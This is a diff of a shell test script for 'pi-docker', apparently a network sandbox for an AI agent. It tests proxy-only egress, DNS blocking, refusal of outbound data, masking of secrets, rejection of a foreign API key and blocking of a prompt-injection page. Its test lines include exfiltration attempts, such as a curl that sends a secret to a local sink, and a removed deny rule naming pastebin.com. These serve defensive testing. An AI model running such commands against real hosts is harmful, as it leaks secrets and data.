@@ -11,8 +11,6 @@ WORK="$(mktemp -d)"
 SINK="pi-docker-sink"
 export PI_DOCKER_HOME="$WORK/state"
 export PI_DOCKER_LOG_DIR="$WORK/logs"
-export PI_DOCKER_CONFIG_DIR="$WORK/config"
-export PI_DOCKER_RUNTIME_DIR="$WORK/run"
 trap 'docker rm -f "$SINK" >/dev/null 2>&1; rm -rf "$WORK"' EXIT
 
 fail() {
@@ -60,24 +58,43 @@ in_container 'touch created && touch ~/.pi/agent/created' >/dev/null
 [ -f "$WORK/project/created" ] || fail "workspace not writable"
 [ -f "$PI_DOCKER_HOME/agent/created" ] || fail "state directory not writable"
 
-# Check levels 1 and 2: only the model provider is reachable, through the
-# proxy, and nothing else, not even DNS
+# Check that every level reaches the provider through the proxy, also from
+# Node, and that nothing gets around the proxy, not even DNS
 NODE_FETCH='node -e "fetch(process.argv[1]).then(r => console.log(r.status))"'
-for level in 1 2; do
+for level in 1 2 3; do
 	in_container "$(http_code https://api.anthropic.com/v1/models)" --level "$level" |
 		grep -qx 401 || fail "level $level: provider not reachable"
 	in_container "$NODE_FETCH https://api.anthropic.com/v1/models" --level "$level" |
 		grep -qx 401 || fail "level $level: Node fetch ignores the proxy"
-	in_container "$(http_code https://example.com)" --level "$level" | grep -qx 000 ||
-		fail "level $level: other host reachable"
-	in_container "$(http_code https://1.1.1.1)" --level "$level" | grep -qx 000 ||
-		fail "level $level: raw IP reachable"
 	in_container "curl -s -m 5 --noproxy '*' https://1.1.1.1 || echo blocked" --level "$level" |
 		grep -q blocked || fail "level $level: direct connection without the proxy"
 	in_container 'getent hosts example.com || echo blocked' --level "$level" |
 		grep -q blocked || fail "level $level: external DNS resolves"
-	in_container "$(http_code https://example.com)" --level "$level" --allow example.com |
-		grep -qx 200 || fail "level $level: --allow does not allow the host"
+done
+
+# Check level 1: only the provider is reachable
+in_container "$(http_code https://example.com)" --level 1 | grep -qx 000 ||
+	fail "level 1: other host reachable"
+in_container "$(http_code https://1.1.1.1)" --level 1 | grep -qx 000 ||
+	fail "level 1: raw IP reachable"
+in_container "$(http_code https://example.com)" --level 1 --allow example.com |
+	grep -qx 200 || fail "level 1: --allow does not allow the host"
+
+# Check levels 2 and 3: the web is read-only. Sending data is refused, and
+# the answer names the command that allows the host.
+for level in 2 3; do
+	in_container "$(http_code https://example.com)" --level "$level" | grep -qx 200 ||
+		fail "level $level: reading the web does not work"
+	in_container "curl -s -m 10 --data x https://example.com" --level "$level" |
+		grep -q 'pi-docker -c --allow example.com' ||
+		fail "level $level: sending data to a web host not refused"
+	if in_container "curl -s -m 10 --data x https://example.com" --level "$level" \
+		--allow example.com | grep -q 'pi-docker blocked'; then
+		fail "level $level: --allow does not allow sending"
+	fi
+	in_container "curl -s -m 10 \"https://example.com/?q=$(printf 'a%.0s' $(seq 1 1200))\"" \
+		--level "$level" | grep -q 'could carry data out' ||
+		fail "level $level: long URL not refused"
 done
 
 # Check level 2: a foreign key for the provider is refused
@@ -85,8 +102,8 @@ FOREIGN="sk-ant-api03-$(printf 'evil%.0s' 1 2 3 4 5 6 7 8)"
 in_container "curl -s -m 10 -H 'x-api-key: $FOREIGN' https://api.anthropic.com/v1/files" |
 	grep -q 'not yours' || fail "level 2: foreign credential not blocked"
 
-# Check level 2: secrets leave the proxy masked. A local fake paste site
-# echoes what arrived.
+# Check level 2: secrets leave the proxy masked, in reads and in writes. A
+# local fake website echoes what arrived.
 docker network create pi-docker-egress >/dev/null 2>&1 || true
 docker run -d --rm --name "$SINK" --network pi-docker-egress \
 	--mount "type=bind,src=$ROOT/tests/sink.py,dst=/sink.py,readonly" \
@@ -98,21 +115,20 @@ case "$LEAK" in
 *) fail "level 2: secrets not masked: $LEAK" ;;
 esac
 case "$LEAK" in *"$SECRET"* | *10.96.0.42*) fail "level 2: a secret leaked" ;; esac
+LEAK="$(in_container "curl -s -m 10 'http://$SINK/read?k=$SECRET'")"
+case "$LEAK" in *"$SECRET"*) fail "level 2: a secret leaked in a read" ;; esac
 grep -q '"masked"' "$PI_DOCKER_LOG_DIR"/*.jsonl || fail "level 2: no decision log"
 
-# Check level 3: web hosts need a rule or an approver
-in_container "curl -s -m 10 https://example.com" --level 3 | grep -q 'pi-docker --approve' ||
-	fail "level 3: web host reachable without approval"
-mkdir -p "$PI_DOCKER_CONFIG_DIR"
-printf '%s\n' example.com "$SINK/attack" '!pastebin.com' >"$PI_DOCKER_CONFIG_DIR/allow.txt"
-in_container "$(http_code https://example.com)" --level 3 | grep -qx 200 ||
-	fail "level 3: web rule does not allow the host"
-in_container "$(http_code https://pastebin.com)" --level 3 | grep -qx 000 ||
-	fail "level 3: deny rule does not block the host"
+# Check level 2: pages are not scanned
+in_container "curl -s -m 60 http://$SINK/attack" | grep -q 'fastcsv' ||
+	fail "level 2: the attack page does not arrive"
 
-# Check level 3: pi-guard blocks a page with a hidden prompt injection
+# Check level 3: pi-guard blocks a page with a hidden prompt injection and
+# names the command that trusts the host
 in_container "curl -s -m 60 http://$SINK/attack" --level 3 | grep -q 'prompt injection' ||
 	fail "level 3: pi-guard did not block the injection"
+in_container "curl -s -m 60 http://$SINK/attack" --level 3 --trust "$SINK" |
+	grep -q 'fastcsv' || fail "level 3: --trust does not skip pi-guard"
 
 # Check level 0: the open network of v0.2
 in_container "$(http_code https://example.com)" --open-network | grep -qx 200 ||
